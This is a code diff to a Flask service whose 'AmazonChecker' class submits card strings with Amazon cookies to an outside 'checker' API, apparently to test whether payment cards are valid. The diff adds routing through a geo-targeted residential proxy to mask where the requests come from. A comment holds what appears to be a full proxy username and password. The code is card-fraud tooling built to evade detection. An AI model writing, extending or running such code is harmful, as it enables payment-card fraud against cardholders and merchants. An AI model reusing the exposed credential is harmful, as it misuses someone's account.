@@ -6,16 +6,31 @@ import os
 
 app = Flask(__name__)
 
+
 # Configuración para producción - PERMITE tu dominio de Hostinger
 CORS(app, origins=["*"])
 
 class AmazonChecker:
-    def __init__(self):
+    def __init__(self, proxy_url=None):
         self.api_url = "https://leviatan-chk.site/amazon/leviatan"
         self.headers = {
             "Content-Type": "application/json",
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
         }
+        self.proxy_url = proxy_url  # Ej: "http://user:pass@host:port"
+        # Preparar el diccionario de proxies para requests
+        self.proxies = None
+        if self.proxy_url:
+            # Asegurar que tenga esquema (http://)
+            if not self.proxy_url.startswith(('http://', 'https://')):
+                self.proxy_url = 'http://' + self.proxy_url
+            self.proxies = {
+                'http': self.proxy_url,
+                'https': self.proxy_url
+            }
+            print(f"🔄 Proxy configurado: {self.proxy_url.split('@')[0][:20]}...@...")  # Log parcial por seguridad
+        else:
+            print("⚠️ No se usará proxy")
     
     def check_single_card(self, card: str, cookies: str) -> dict:
         data = {
@@ -32,6 +47,8 @@ class AmazonChecker:
                 self.api_url, 
                 json=data, 
                 headers=self.headers,
+                proxies=self.proxies,   # <-- Añadir esta línea
+
                 timeout=60
             )
             result = response.json()
@@ -102,7 +119,10 @@ class AmazonChecker:
                 "raw_response": None
             }
 
-checker = AmazonChecker()
+
+proxy_url = os.environ.get('PROXY_URL')  # Ej: "smart-a09ihpdqylj1_area-MX_state-AGUASCALIENTES:oXndXto2LxcXApUb@proxy.smartproxy.net:3120"
+checker = AmazonChecker(proxy_url=proxy_url)
+
 
 @app.route('/')
 def home():
